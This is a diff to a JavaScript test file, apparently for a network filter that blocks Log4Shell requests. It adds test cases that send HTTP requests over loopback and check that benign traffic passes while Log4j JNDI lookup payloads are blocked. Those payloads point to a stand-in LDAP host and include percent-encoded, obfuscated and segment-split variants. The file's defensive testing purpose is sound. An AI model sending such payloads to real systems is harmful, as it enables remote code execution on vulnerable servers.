@@ -46,3 +46,16 @@ export const e2e = ({ url }) => [
   { name: "a percent-encoded lookup in the query", curl: [`${url}/?q=%24%7Bjndi%3Aldap%3A%2F%2F203.0.113.9%2Fa%7D`], want: "cut" },
   { name: "an ordinary request", curl: ["-H", "X-Api-Version: 2", `${url}/?q=hello`], want: "served" },
 ];
+
+/* In the kernel: test/kernel.mjs loads the policy into the real program and
+ * sends these over loopback TCP, each chunk a segment of its own. */
+export async function kernel({ withPolicy, carried, blocked, get, segs, pad, upload, root, readFileSync }) {
+  const truth = JSON.parse(readFileSync(new URL("test/fixtures/log4j-2.14.1-lookups.json", root), "utf8")).cases.filter((c) => c.fired);
+  await withPolicy({}, async () => {
+    await carried("a 300 kB binary upload is carried whole", segs(upload(300_000)));
+    await carried("template placeholders", [`POST /tpl HTTP/1.1\r\nHost: t\r\n\r\nHello \${user.name}, total \${amount}`]);
+    for (const c of truth) { const v = Buffer.from(c.value, "base64").toString("latin1"); await blocked(`Log4j resolved "${c.label}"`, [get("/", `X-Api-Version: ${v}\r\n`)]); }
+    await blocked("the lookup split inside its opening", [`GET / HTTP/1.1\r\nHost: t\r\nUser-Agent: $`, `{jn`, `di:ldap://203.0.113.9/a}\r\n\r\n`]);
+    await blocked("a lookup 9 kB into a body", [`POST /api HTTP/1.1\r\nHost: t\r\n\r\n`, ...segs(pad(9000)), `{"u":"\${\${lower:j}ndi:ldap://203.0.113.9/a}"}`]);
+  });
+}
